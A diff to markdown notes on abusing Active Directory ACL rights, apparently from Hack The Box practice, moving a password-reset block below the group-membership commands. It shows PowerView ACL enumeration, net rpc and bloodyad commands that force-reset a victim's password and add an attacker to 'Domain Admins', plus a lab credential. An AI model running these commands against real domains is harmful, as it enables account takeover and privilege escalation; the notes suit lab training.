@@ -17,11 +17,7 @@ ACL permissions wley has over group "GPO Management"
 Get-DomainObjectAcl -ResolveGUIDs -Identity "GPO Management" | ? {$_.SecurityIdentifier -eq $sid}
 ```
 ### ACE 
-**ForceChangePassword** - Change Password.    
-```
-net rpc password "TargetUser" "test@password123" -U "sequel.htb"/"ControlledUser"%"WqSZAF6CysDQbGb3" -S "10.10.11.51"
-bloodyad --host ip -d domain -u username -p pwd set password victim 'NewPassw0rd!'
-```
+**ForceChangePassword** - Change Password.    +
 
 **GenericAll** - Over User/Group Change Password/add to group.
 
@@ -61,7 +57,11 @@ Add the user to the target group
 net rpc group addmem "TargetGroup" "TargetUser" -U "DOMAIN"/"ControlledUser"%"Password" -S "DomainController"
 bloodyad --host ip -d domain -u attacker -p pwd add groupMember "Domain Admins" attacker
 ```
-
+Change Password
+```
+net rpc password "TargetUser" "test@password123" -U "sequel.htb"/"ControlledUser"%"WqSZAF6CysDQbGb3" -S "10.10.11.51"
+bloodyad --host ip -d domain -u username -p pwd set password victim 'NewPassw0rd!'
+```
 ### Abusing WriteOwner over User
 ```
 sudo timedatectl set-ntp off                                                                                          
